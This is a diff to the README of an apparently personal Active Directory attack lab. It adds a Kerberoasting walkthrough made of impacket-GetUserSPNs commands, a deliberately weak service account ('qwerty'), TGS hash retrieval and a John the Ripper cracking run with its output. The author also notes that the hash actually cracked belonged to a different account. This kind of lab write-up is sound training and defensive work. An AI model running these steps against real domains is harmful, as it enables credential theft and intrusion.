@@ -106,6 +106,8 @@ For the complete Active Directory provisioning process, including domain creatio
 
 **[AD Genesis – Automated Active Directory Provisioning & Workstation Administration](https://github.com/AdityaBhatt3010/AD-Genesis)**
 
+**Important:** Use **AD Genesis v1.1.1 or later** for the Kerberoasting demonstrations in this repository. Earlier versions do not include the Kerberoastable user provisioning functionality required for these PoCs.
+
 ### Previous Tool Guides
 
 I also maintain separate introductory guides covering basic setup and commands. This repository skips the initial setup and focuses on the practical demonstrations and further enumeration.
@@ -754,24 +756,151 @@ More importantly, we can start identifying interesting relationships and potenti
 
 ## 🎟️ Kerberoasting
 
-<badge color="warning">WORK IN PROGRESS</badge>
+Kerberoasting is an Active Directory attack technique involving accounts configured with Service Principal Names (SPNs). It allows a domain user to request service tickets for SPN-associated accounts and assess the returned ticket material offline.
 
-**THIS SECTION IS WIP — TO BE COMPLETED SOON!**
+### 1. Initial SPN Enumeration
 
-Kerberoasting is an Active Directory attack technique involving accounts configured with Service Principal Names (SPNs).
+First, let's check whether we have any Kerberoastable accounts in our domain.
 
-The upcoming demonstration will cover:
+**A: Kali Linux**
 
-- SPN enumeration.
-- Identifying service accounts.
-- Kerberos service ticket requests.
-- Extracting ticket material.
-- Offline password-strength assessment.
-- Understanding the security implications of weak service account passwords.
+```bash
+impacket-GetUserSPNs Adi.com/bwright:qwerty -dc-ip 192.168.136.131 -request
+```
 
-Impacket's `GetUserSPNs` will be one of the utilities covered here.
+Initially, the output returned:
 
-The practical PoC, commands, output and screenshots will be added in the upcoming update.
+```text
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies
+
+No entries found!
+```
+
+Hmm... I never created any Kerberoastable users. Of course! 😭
+
+### 2. Adding a Kerberoastable User
+
+**Note:** Use **AD Genesis v1.1.1 or later** for this demonstration. Kerberoastable user provisioning is supported in these versions, so the required configuration is already handled by the updated provisioning script.
+
+Since I had created the rest of my domain users and groups using an earlier version of AD Genesis, I did not want to provision them again just to add one service account. For this PoC, I created a separate `op2.json` file containing only the new user:
+
+```json
+{
+    "name": "ftp svc",
+    "password": "qwerty",
+    "kerberoastable": {
+        "spn": "ftp"
+    }
+}
+```
+
+The `kerberoastable` property specifies the SPN service name to be registered for this account. In this case, the account is configured with the `ftp` SPN.
+
+If you're setting up the lab from scratch using **AD Genesis v1.1.1 or later**, you can simply include this user object in your main `AD_Schema.json` alongside the rest of your users. No separate `op2.json` file is necessary; the updated provisioning workflow takes care of the Kerberoastable account configuration.
+
+For my existing lab, I used `op2.json` only to add this one service account, leaving the users and groups already created by the earlier provisioning run undisturbed.
+
+**DC: PowerShell (Administrator)**
+
+```powershell
+.\genAD.ps1 .\op2.json
+```
+
+![](AD/7/15.png)
+
+### 3. Kerberoasting from Kali
+
+Now let's rerun the SPN enumeration command.
+
+**A: Kali Linux**
+
+```bash
+impacket-GetUserSPNs Adi.com/bwright:qwerty -dc-ip 192.168.136.131 -request
+```
+
+This time, we get some interesting results:
+
+```text
+ServicePrincipalName  Name     MemberOf  PasswordLastSet             LastLogon  Delegation
+--------------------  -------  --------  --------------------------  ---------  ----------
+http/hsvc.Adi.com     hsvc               2026-11-30 06:15:01.234988  <never>
+ftp/ftp svc.Adi.com   ftp svc            2026-11-30 06:33:15.013335  <never>
+```
+
+Notice that we now have two SPN-associated accounts.
+
+The `http` entry belongs to another test account that I had created earlier. Ignore that one for this demonstration. Our target is:
+
+```text
+ftp/ftp svc.Adi.com
+```
+
+The command also retrieves Kerberos TGS ticket material for the identified accounts. The returned hashes can be used for offline password-strength assessment.
+
+A few things to note:
+
+- **SPN:** Service Principal Name associated with the account.
+- **Name:** The corresponding AD service account.
+- **PasswordLastSet:** When the account password was last changed.
+- **TGS:** Kerberos Ticket Granting Service ticket.
+
+![](AD/7/16.png)
+
+### 4. Cracking the Kerberos Hash
+
+Now, let's move to the cracking part.
+
+First, navigate to our working directory:
+
+```bash
+cd ~/Desktop/AD
+```
+
+I was in `/usr/bin` during the original run, probably because I had opened the system terminal from the previous BloodHound session and forgotten to check the working directory. 🗿
+
+Create a separate directory for the Kerberoasting exercise:
+
+```bash
+mkdir kerberoast
+cd kerberoast
+```
+
+Save the complete `$krb5tgs$23$...` hash from the Impacket output into `test.hash`:
+
+```bash
+nano test.hash
+```
+
+Paste the hash on a single line, save the file, and run John the Ripper:
+
+```bash
+john test.hash
+```
+
+The recorded output was:
+
+```text
+Created directory: /root/.john
+Using default input encoding: UTF-8
+Loaded 1 password hash (krb5tgs, Kerberos 5 TGS etype 23 [MD4 HMAC-MD5 RC4])
+Will run 4 OpenMP threads
+Proceeding with single, rules:Single
+Press 'q' or Ctrl-C to abort, almost any other key for status
+Almost done: Processing the remaining buffered candidate passwords, if any.
+Proceeding with wordlist:/usr/share/john/password.lst
+qwerty           (?)
+1g 0:00:00:00 DONE 2/3 (2026-11-30 06:19) 100.0g/s 102400p/s 102400c/s 102400C/s 123456..random
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed.
+```
+
+The recorded cracking run recovered `qwerty`. One detail to verify before treating this as a confirmed crack of `ftp svc`: the hash pasted into the original `test.hash` command starts with `$krb5tgs$23$*hsvc$...`, which identifies the separate `hsvc` account, not `ftp svc`. To demonstrate cracking the FTP service account specifically, use the `ftp svc` hash from the Impacket output and confirm the result against that hash.
+
+![](AD/7/17.png)
+
+This demonstrates how weak service-account passwords can expose Active Directory environments to Kerberoasting attacks.
+
+**A small takeaway:** A domain user can request service tickets for accounts with registered SPNs; administrative privileges are not inherently required to request those tickets. The security risk comes from service-account passwords that are weak enough to be recovered through offline cracking.
 
 ---
 
@@ -794,15 +923,29 @@ The practical PoC, commands, output and screenshots will be added in the upcomin
 
 ---
 
-## ☠️ What's Next?
+## ☠️ The Hunt Continues
 
-This was my first proper Active Directory attack lab, and we've only scratched the surface.
+And that's a wrap!
 
-The next write-up will focus entirely on BloodHound, its collection methods, graph analysis, attack-path discovery and practical demonstrations.
+We've covered quite a bit in this lab, from initial reconnaissance and SMB authentication testing to Active Directory enumeration, remote execution, BloodHound collection and Kerberoasting.
 
-Kerberoasting will follow as well.
+But Active Directory security is a much bigger playground.
 
-For now, happy hunting.
+There's still plenty to explore, including:
+
+- BloodHound attack-path analysis and privilege escalation.
+- ACL abuse and delegation attacks.
+- AS-REP Roasting and other Kerberos-related attack techniques.
+- Lateral movement and persistence.
+- Detection opportunities and defensive countermeasures.
+
+These are potential areas for further exploration as the project evolves.
+
+For now, AD Reaper v1.0.0 marks the completion of this hands-on lab.
+
+Until the next hunt.
+
+**Happy hunting.** 🐉
 
 **Aditya Bhatt**
 
